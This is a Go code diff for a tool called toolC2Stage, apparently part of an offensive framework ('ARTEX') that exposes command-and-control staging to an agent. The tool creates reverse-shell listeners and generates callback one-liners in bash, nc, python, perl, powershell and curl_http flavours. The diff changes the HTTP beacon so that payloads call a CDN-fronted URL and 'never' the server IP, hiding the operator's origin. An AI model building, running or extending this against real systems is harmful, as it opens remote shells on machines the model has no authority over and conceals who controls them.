@@ -71,7 +71,7 @@ func (s *Server) toolC2Stage() actool.CoreTool {
 		objSchema(map[string]any{
 			"name":          strParam("optional listener name (default: auto-generated)"),
 			"port":          map[string]any{"type": "integer", "description": "optional port in 4441-4450; auto-picked when empty"},
-			"callback_host": strParam("host the target dials back to (ARTEX server's public IP/hostname); REQUIRED for remote targets, omit for localhost"),
+			"callback_host": strParam("host the target dials back to. For curl_http prefer the server's CDN-fronted URL (https://…) — it is the default when configured; a bare IP exposes the server. REQUIRED for remote tcp targets, omit for localhost"),
 			"kind":          strParam("one-liner flavor: bash|nc|nc_mkfifo|python|perl|powershell|curl_http (default bash; curl_http opens an HTTP polling listener — best through firewalls/CDN)"),
 		}),
 		func(ctx context.Context, in json.RawMessage) (actool.Result, error) {
@@ -94,7 +94,8 @@ func (s *Server) toolC2Stage() actool.CoreTool {
 				return actool.Errorf("unsupported kind (use bash|nc|nc_mkfifo|python|perl|powershell|curl_http)"), nil
 			}
 			listenerType := string(c2.ListenerTypeTCPReverse)
-			if c2.OnelinerKind(kind) == c2.OnelinerCurl {
+			isCurl := c2.OnelinerKind(kind) == c2.OnelinerCurl
+			if isCurl {
 				listenerType = string(c2.ListenerTypeHTTPBeacon)
 			}
 			port := a.Port
@@ -109,11 +110,18 @@ func (s *Server) toolC2Stage() actool.CoreTool {
 			if name == "" {
 				name = fmt.Sprintf("agent-%d", time.Now().Unix())
 			}
+			// Callback resolution: explicit param > the server's public C2 URL
+			// (CDN-fronted, hides the origin) > localhost. A URL callback only
+			// applies to the curl_http channel; tcp flavors dial bare hosts.
+			callback := strings.TrimSpace(a.CallbackHost)
+			if isCurl && callback == "" {
+				callback = c2PublicURL(s.m.pg)
+			}
 			created, err := m.CreateListener(c2.CreateListenerInput{
 				Name:         name,
 				Type:         listenerType,
 				BindPort:     port,
-				CallbackHost: strings.TrimSpace(a.CallbackHost),
+				CallbackHost: callback,
 			})
 			if err != nil {
 				return actool.Errorf("create listener: " + err.Error()), nil
@@ -122,13 +130,21 @@ func (s *Server) toolC2Stage() actool.CoreTool {
 				_ = m.DeleteListener(created.ID) // never leave a dead row behind
 				return actool.Errorf("start listener: " + err.Error()), nil
 			}
-			host := strings.TrimSpace(a.CallbackHost)
-			if host == "" {
-				host = "127.0.0.1"
+			host := callback
+			if isCurl && c2.IsCallbackURL(host) {
+				// CDN-fronted: the payload dials the domain, never the server IP
+			} else {
+				if host == "" {
+					host = "127.0.0.1"
+				}
 			}
 			oli := c2.OnelinerInput{Kind: c2.OnelinerKind(kind), Host: host, Port: port}
-			if c2.OnelinerKind(kind) == c2.OnelinerCurl {
-				oli.HTTPBaseURL = fmt.Sprintf("http://%s:%d", host, port)
+			if isCurl {
+				if c2.IsCallbackURL(host) {
+					oli.HTTPBaseURL = strings.TrimRight(host, "/")
+				} else {
+					oli.HTTPBaseURL = fmt.Sprintf("http://%s:%d", host, port)
+				}
 				oli.ImplantToken = created.ImplantToken
 			}
 			oneliner, err := c2.GenerateOneliner(oli)
